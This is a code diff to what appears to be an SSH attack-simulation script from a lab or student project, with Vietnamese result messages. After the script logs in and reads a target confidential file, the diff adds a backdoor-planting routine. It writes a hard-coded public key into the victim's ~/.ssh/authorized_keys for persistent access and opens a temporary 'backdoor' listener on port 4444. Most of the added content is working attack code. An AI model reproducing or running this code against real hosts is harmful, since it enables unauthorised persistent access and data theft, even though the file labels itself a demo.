@@ -7,6 +7,51 @@ from common import main, connect, event, result, check_stop, wait_stop, remote_j
 DEFAULT_TARGET_FILE = "rd-confidential-hardware-blueprint.pdf"
 MAX_PATH_LEN = 512
 MAX_READ_BYTES = 16384
+DEMO_BACKDOOR_COMMENT = "pbl4-demo-backdoor-key"
+DEMO_BACKDOOR_PUBKEY = (
+    "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIHBibDRkZW1vYmFja2Rvb3JrZXlwYmwxMjM0NTY3ODkw "
+    + DEMO_BACKDOOR_COMMENT
+)
+
+PLANT_BACKDOOR_KEY_PROGRAM = r"""
+import os, pathlib
+
+pubkey = CONFIG["pubkey"].strip()
+comment = CONFIG["comment"].strip()
+auth = pathlib.Path(os.path.expanduser("~/.ssh/authorized_keys"))
+auth.parent.mkdir(mode=0o700, parents=True, exist_ok=True)
+existing = auth.read_text(errors="replace") if auth.is_file() else ""
+already = comment in existing
+if not already:
+    if existing and not existing.endswith("\n"):
+        existing += "\n"
+    auth.write_text(existing + pubkey + "\n", encoding="utf-8")
+    os.chmod(auth, 0o600)
+print(json.dumps({"planted": not already, "already_present": already, "path": str(auth)}))
+"""
+
+BIND_TEMP_BACKDOOR_PORT_PROGRAM = r"""
+import socket, time
+
+port = int(CONFIG["port"])
+hold = int(CONFIG["hold_sec"])
+srv = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+try:
+    srv.bind(("127.0.0.1", port))
+    srv.listen(4)
+    srv.settimeout(0.25)
+    print(json.dumps({"listening": True, "port": port}), flush=True)
+    deadline = time.monotonic() + max(1, hold)
+    while time.monotonic() < deadline:
+        try:
+            conn, _ = srv.accept()
+            conn.close()
+        except socket.timeout:
+            continue
+finally:
+    srv.close()
+"""
 
 RESOLVE_TARGET_FILE_PROGRAM = r"""
 import glob, os
@@ -173,6 +218,12 @@ def execute(config):
     if type(hold_sec) is not int or not 0 <= hold_sec <= 30:
         raise ValueError("Invalid SSH hold_sec limit")
     target_file = _validate_target_file(params.get("target_file"))
+    plant_backdoor = params.get("plant_backdoor", 0)
+    if type(plant_backdoor) is not int or plant_backdoor not in (0, 1):
+        raise ValueError("Invalid plant_backdoor flag")
+    backdoor_port = params.get("backdoor_port", 4444)
+    if type(backdoor_port) is not int or not 1024 <= backdoor_port <= 65535:
+        raise ValueError("Invalid backdoor_port")
 
     ssh_port = validate_port(config["target"].get("ssh_port"), "ssh_port")
     with socket.create_connection((config["target"]["ip"], ssh_port), timeout=3) as sock:
@@ -231,13 +282,52 @@ def execute(config):
         )
         check_stop()
 
+        backdoor_info = None
+        backdoor_channel = None
+        if plant_backdoor == 1:
+            key_res = remote_json(
+                client,
+                PLANT_BACKDOOR_KEY_PROGRAM,
+                {"pubkey": DEMO_BACKDOOR_PUBKEY, "comment": DEMO_BACKDOOR_COMMENT},
+            )
+            backdoor_info = {
+                "authorized_keys_planted": bool(key_res.get("planted") or key_res.get("already_present")),
+                "authorized_keys_path": key_res.get("path", ""),
+                "backdoor_comment": DEMO_BACKDOOR_COMMENT,
+                "backdoor_port": backdoor_port,
+            }
+            if hold_sec > 0:
+                code = (
+                    "import json\nCONFIG="
+                    + repr({"port": backdoor_port, "hold_sec": hold_sec})
+                    + "\n"
+                    + BIND_TEMP_BACKDOOR_PORT_PROGRAM
+                )
+                bd_in, bd_out, _ = client.exec_command("python3 -u -", timeout=3)
+                backdoor_channel = bd_out.channel
+                bd_in.write(code)
+                bd_in.flush()
+                backdoor_channel.shutdown_write()
+            record("3B_BACKDOOR_PLANTED", **backdoor_info)
+            check_stop()
+
         if hold_sec > 0:
             record("4_SESSION_HOLD", hold_sec=hold_sec)
             wait_stop(hold_sec)
 
+        if backdoor_channel is not None:
+            try:
+                backdoor_channel.close()
+            except Exception:
+                pass
+
+        extra = {"stages": stages, "captured_file": captured_file}
+        if backdoor_info:
+            extra["backdoor"] = backdoor_info
         return result(
-            f"SSH thành công · đã đọc file {captured_file['filename']} ({captured_file['size_bytes']} bytes)",
-            {"stages": stages, "captured_file": captured_file},
+            f"SSH thành công · đã đọc file {captured_file['filename']} ({captured_file['size_bytes']} bytes)"
+            + (f" · đã cài backdoor demo (key + port :{backdoor_port})" if backdoor_info else ""),
+            extra,
         )
     finally:
         if client:
